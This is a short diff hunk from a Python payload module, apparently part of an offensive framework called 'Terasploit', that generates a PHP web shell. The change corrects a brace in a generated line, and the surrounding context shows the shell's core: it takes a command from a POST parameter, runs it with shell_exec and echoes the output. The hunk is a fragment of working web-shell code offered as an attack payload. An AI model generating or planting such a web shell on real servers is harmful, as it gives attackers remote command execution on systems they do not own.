@@ -51,7 +51,7 @@ class TerasploitModule(Payload):
             "    exit;",
             "}",
             # Interactive command execution.
-            f"if (isset($_POST['{shell_param}'])) " + "{{",
+            f"if (isset($_POST['{shell_param}'])) " + "{",
             f"    $output = shell_exec($_POST['{shell_param}'] . ' 2>&1');",
             "    echo $output === null ? '' : $output;",
             "    exit;",
